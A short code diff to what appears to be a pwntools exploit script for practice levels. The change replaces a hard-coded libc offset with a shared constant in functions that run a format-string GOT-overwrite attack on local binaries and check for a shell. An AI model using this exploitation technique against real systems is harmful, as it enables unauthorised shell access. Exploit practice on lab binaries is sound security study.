@@ -6,7 +6,8 @@ def _attack(binary_name: str) -> bool:
     """`binary_name` に GOT 書き換えを撃ち、「uid= が出たか（＝シェルが取れたか）」を返す。"""
     elf = ELF(f"./{binary_name}", checksec=False)
     libc = ELF(LIBC_PATH, checksec=False)
-    LIBC_OFF = 0x22f1c        # %45$p の値の libc 先頭からのオフセット（実測）
+    # %45$p が指すのは common.LIBC_RET_OFF と同じ戻り先（実測で同値）。定数は1か所に置く。
+    LIBC_OFF = LIBC_RET_OFF
 
     for attempt in range(1, 31):
         io = process(f"./{binary_name}")
@@ -59,7 +60,8 @@ def run_level15() -> bool:
     """
     elf = ELF("./hello_aarch64_fmt_lazy", checksec=False)
     libc = ELF(LIBC_PATH, checksec=False)
-    LIBC_OFF = 0x22f1c        # %45$p の値の libc 先頭からのオフセット（実測）
+    # %45$p が指すのは common.LIBC_RET_OFF と同じ戻り先（実測で同値）。定数は1か所に置く。
+    LIBC_OFF = LIBC_RET_OFF
 
     for attempt in range(1, 31):
         io = process("./hello_aarch64_fmt_lazy")
